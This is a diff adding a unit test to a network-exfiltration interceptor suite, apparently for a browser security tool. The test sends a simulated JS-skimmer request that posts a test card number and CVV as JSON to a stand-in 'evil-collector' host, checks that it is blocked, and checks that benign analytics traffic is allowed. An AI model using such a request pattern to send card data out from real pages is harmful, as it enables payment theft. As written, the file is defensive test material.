@@ -264,4 +264,23 @@ describe('NetworkExfiltrationInterceptor (Phase 2: Network-Level Interception)',
       vi.unstubAllGlobals();
     }
   });
+
+  it('intercepts cross-origin payment card + CVV JSON exfiltration even without Vault items, without blocking benign telemetry', () => {
+    vi.mocked(VaultScanner.scanTextSync).mockReturnValue({ triggers: [], matchedItems: [] });
+
+    const blocked = dispatchNetEvent(
+      'https://evil-collector.sova-demo.invalid/exfil',
+      '{"card":"4149 4991 1234 5674","cvv":"739","source":"js_skimmer_demo"}'
+    );
+    expect(blocked).toBe(true);
+    expect(UnifiedFrictionModal.show).toHaveBeenCalledTimes(1);
+
+    vi.mocked(UnifiedFrictionModal.show).mockClear();
+    const benignBlocked = dispatchNetEvent(
+      'https://analytics.example.net/event',
+      '{"event":"ping","count":123}'
+    );
+    expect(benignBlocked).toBe(false);
+    expect(UnifiedFrictionModal.show).not.toHaveBeenCalled();
+  });
 });
